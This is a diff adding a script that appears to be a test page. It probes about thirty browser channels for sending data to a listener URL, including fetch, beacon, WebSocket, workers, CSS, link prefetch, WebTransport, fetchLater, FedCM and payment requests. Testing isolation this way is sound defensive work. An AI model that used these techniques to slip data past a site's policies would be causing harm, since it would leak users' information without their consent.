@@ -1,0 +1,93 @@
+<!-- Sends something out without leaving the page. -->
+<script>
+  {
+    const loads = (element) =>
+      new Promise((resolve) => {
+        element.onload = () => resolve("it loaded");
+        element.onerror = () => resolve("");
+      });
+    attack("fetch", async (url) => `status ${(await fetch(url("fetch"))).status}`);
+    attack("fetch, no-cors", async (url) => `a ${(await fetch(url("fetch-no-cors"), { mode: "no-cors" })).type} answer`);
+    attack("XMLHttpRequest", (url) => {
+      const request = new XMLHttpRequest();
+      request.open("POST", url("xhr"));
+      const done = loads(request);
+      request.send("data");
+      return done;
+    });
+    attack("beacon", (url) => {
+      navigator.sendBeacon(url("beacon"), "data");
+    });
+    attack("WebSocket", (url) => {
+      const socket = new WebSocket(url("websocket").replace("http", "ws"));
+      return new Promise((resolve) => {
+        socket.onopen = () => resolve("it opened");
+        socket.onerror = () => resolve("");
+      });
+    });
+    attack("EventSource", (url) => {
+      const source = new EventSource(url("eventsource"));
+      return new Promise((resolve) => {
+        source.onopen = () => resolve("it opened");
+        source.onerror = () => resolve("");
+      });
+    });
+    for (const [tag, field] of [["img", "src"], ["script", "src"], ["video", "src"], ["audio", "src"], ["embed", "src"], ["object", "data"]]) attack(tag, (url) => loads(add(tag, { [field]: url(tag) })));
+    for (const rel of ["stylesheet", "preconnect", "dns-prefetch", "prefetch", "preload", "modulepreload", "icon", "manifest"]) attack(`link ${rel}`, (url) => loads(add("link", { rel, as: "image", href: url(`link-${rel}`) })));
+    attack("style", (url) => {
+      add("style", { textContent: `@import "${url("import")}"; @font-face { font-family: out; src: url(${url("font")}); } h1 { font-family: out; background: url(${url("background")}); cursor: url(${url("cursor")}), auto; }` });
+    });
+    attack("svg image", (url) => {
+      add("div", { innerHTML: `<svg><image href="${url("svg-image")}"/><use href="${url("svg-use")}#x"/></svg>` });
+    });
+    attack("speculation rules", (url) => {
+      add("script", { type: "speculationrules", textContent: JSON.stringify({ prefetch: [{ urls: [url("speculation")], eagerness: "immediate" }], prerender: [{ urls: [url("prerender")], eagerness: "immediate" }] }) });
+    });
+    attack("worker", (url) => {
+      const worker = new Worker(URL.createObjectURL(new Blob([`fetch("${url("worker")}").then(() => postMessage("it sent"))`])));
+      return new Promise((resolve) => {
+        worker.onmessage = ({ data }) => resolve(data);
+        worker.onerror = () => resolve("");
+      });
+    });
+    attack("shared worker", (url) => {
+      const { port } = new SharedWorker(url("shared-worker"));
+      return new Promise((resolve) => (port.onmessage = () => resolve("it runs")));
+    });
+    attack("shared worker with its own code", (url) => {
+      const { port } = new SharedWorker(URL.createObjectURL(new Blob([`onconnect = ({ ports: [port] }) => fetch("${url("shared-code")}").then(() => port.postMessage("it sent"))`])));
+      return new Promise((resolve) => (port.onmessage = ({ data }) => resolve(data)));
+    });
+    // Over UDP, which the listener hears too.
+    attack("WebTransport", async (url) => {
+      await new WebTransport(url("webtransport").replace(/^http:/, "https:")).ready;
+      return "it opened";
+    });
+    attack("fetchLater", async (url) => {
+      fetchLater(url("fetch-later"), { activateAfter: 0 });
+      await wait(1500);
+    });
+    attack("attribution of a picture", (url) => {
+      add("div", { innerHTML: `<img attributionsrc="${url("attribution-img")}" src="data:,">` });
+      const script = document.createElement("script");
+      script.setAttribute("attributionsrc", url("attribution-script"));
+      script.src = "data:,";
+      document.body.append(script);
+    });
+    attack("signing in with a provider", async (url) => {
+      // WebKit doesn't know `identity`, and answers null.
+      return (await navigator.credentials.get({ identity: { mode: "active", providers: [{ configURL: url("fedcm.json"), clientId: "x" }] } })) ? "it signed in" : "";
+    });
+    attack("payment", async (url) => {
+      const request = new PaymentRequest([{ supportedMethods: url("payment") }], { total: { label: "x", amount: { currency: "USD", value: "1" } } });
+      await request.canMakePayment();
+      await request.show();
+      return "it asked";
+    });
+    attack("import", async (url) => {
+      await import(url("import-module"));
+      return "it loaded";
+    });
+    attack("bundled tool's file", async () => `status ${(await fetch(`${APP}/tools/cyberchef/index.html`)).status}`);
+  }
+</script>
